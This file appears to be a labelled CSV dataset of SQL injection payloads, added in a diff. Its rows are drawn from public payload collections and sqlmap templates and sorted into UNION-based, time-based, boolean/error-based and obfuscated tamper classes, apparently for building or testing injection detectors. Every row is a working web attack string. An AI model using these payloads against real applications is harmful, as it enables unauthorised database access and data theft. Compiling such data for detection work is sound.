+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20--",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::d80b9bbe20
+"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16#",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::a31229f2cf
+(SELECT * FROM (SELECT(SLEEP(5)))ecMj),PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::088c7c50b8
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24#",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::c6aba1105a
+"1    )      )     or exp   (   ~   (   select * from    (   select concat   (   0x7171706a71,   (   select    (   elt   (   6270   =   6270,1    )      )       )   ,0x717a767a71,0x78    )      )    x    )      )     and     (      (    8475   =   8475",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::899a8f7456
+"select * from users where id   =   1 or 1#""   (    union select null,version   (      )    -- 1",Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::bcca1887a0
+"admin"" OR 4819=CONCAT('qqxjq',([QUERY]),'qzqjq')",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::d8325f1147
+"ORDER BY 1,SLEEP(5)#",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::4ba7a8d404
+"admin"" AND 4819=UUID_TO_BIN(CONCAT('qqxjq',([QUERY]),'qzqjq'))",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::6338a5f79a
+"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24#",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::2738cb53be
+"call regexp_substring   (   repeat   (   right   (   char   (   3702   )   ,0   )   ,500000000   )   ,null   )    and    (   '%'   =   '",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::026ef452a6
+"-9175'    )      )     union all select 6174,6174,6174,6174--",Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::d444e516cc
+AND (SELECT * FROM (SELECT(SLEEP(5)))nQIP)--,PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::f9e02336cc
+"-1084'   )    union all select 2634,2634,2634,2634,2634,2634,2634,2634#",Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::c740afb580
+"admin"" AND 4819=getSetting('qqxjq'||CAST(([QUERY]) AS String)||'qzqjq')",Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::3656013e95
+1   )    where 2010   =   2010,Public_Firdhokk_SQLi_Corpus,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::c926c28d49
+1' (CASE WHEN [INFERENCE] THEN 1 ELSE NULL END),Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::0e86344c34
+"1%' and extractvalue   (   7982,concat   (   0x5c,0x7171706a71,   (   select    (   elt   (   7982   =   7982,1    )      )       )   ,0x717a767a71    )      )     and '%'   =   '",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::ef8c8dc545
+"UNION ALL SELECT 1,2,3,4,5,6,7,8",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::b0e6b4fbd6
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14#",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::2ab942216d
+1 (CASE WHEN ([INFERENCE]) THEN 1 ELSE 4819*(SELECT 4819 FROM DUAL UNION SELECT [RANDNUM1] FROM DUAL) END),Upstream_sqlmap_XML::boolean_blind.xml,2_UNION_Based,2_UNION_Based::8d1f427448
+"1%""   )    union all select null,null#",Public_Firdhokk_SQLi_Corpus,2_UNION_Based,2_UNION_Based::1966ae21cf
+"1%""    )      )     and 2388   =   benchmark   (   5000000,md5   (   0x6d457153    )      )    #",Public_Firdhokk_SQLi_Corpus,6_Encoding_Tamper,6_Encoding_Tamper::6474ef811e
+"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22--",PayloadsAllTheThings_PublicRepo,2_UNION_Based,2_UNION_Based::20bf4eb139
+"1    )      )       )    and elt   (   1210   =   1210,sleep   (   5    )      )     and     (      (       (   2341   =   2341",Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::7b6d784b7e
+1'   )    or    (   select * from    (   select   (   sleep   (   5    )      )       )   ydpu   )    and    (   'dqoz' like 'dqoz,Public_Firdhokk_SQLi_Corpus,4_Time_Based,4_Time_Based::3eaf34191b
+1 AND (SELECT (CASE WHEN ([INFERENCE]) THEN NULL ELSE CAST('qX9a' AS NUMERIC) END)) IS NULL,Upstream_sqlmap_XML::boolean_blind.xml,1_Boolean_Based,1_Boolean_Based::ac6fb9d907
+1    )      )     as oqui where 3368   =   3368 order by 1--,Public_Firdhokk_SQLi_Corpus,8_Numeric_Raw_SQL,8_Numeric_Raw_SQL::19298c116e
+"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10",PayloadsAllTheThings_PublicRepo,4_Time_Based,4_Time_Based::5a246c169f
+1 AND 4819=getSetting('qqxjq'||CAST(([QUERY]) AS String)||'qzqjq'),Upstream_sqlmap_XML::error_based.xml,1_Boolean_Based,1_Boolean_Based::36a6bd1238
